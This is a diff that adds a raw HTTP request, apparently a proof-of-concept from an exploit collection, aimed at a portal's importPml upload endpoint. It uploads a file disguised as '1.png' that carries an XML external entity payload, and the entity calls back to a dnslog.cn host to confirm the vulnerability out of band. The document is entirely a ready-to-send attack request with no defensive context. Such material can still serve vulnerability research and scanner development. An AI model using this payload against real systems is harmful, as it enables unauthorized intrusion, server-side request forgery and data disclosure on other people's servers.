@@ -1,0 +1,20 @@
+POST /portal/pt/portalpage/importPml?pageId=login HTTP/1.1
+Host: 
+Content-Type: multipart/form-data; boundary=----WebKitFormBoundarybXJ4bi5uZXQ
+Content-Length: 292
+User-Agent: python-requests/2.23.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+
+------WebKitFormBoundarybXJ4bi5uZXQ
+Content-Disposition: form-data; name="file"; filename="1.png"
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+  <!ENTITY xxe SYSTEM "http://tz1wqu.dnslog.cn">
+]>
+<root>
+  <TextResult>&xxe;</TextResult>
+</root>
+------WebKitFormBoundarybXJ4bi5uZXQ--
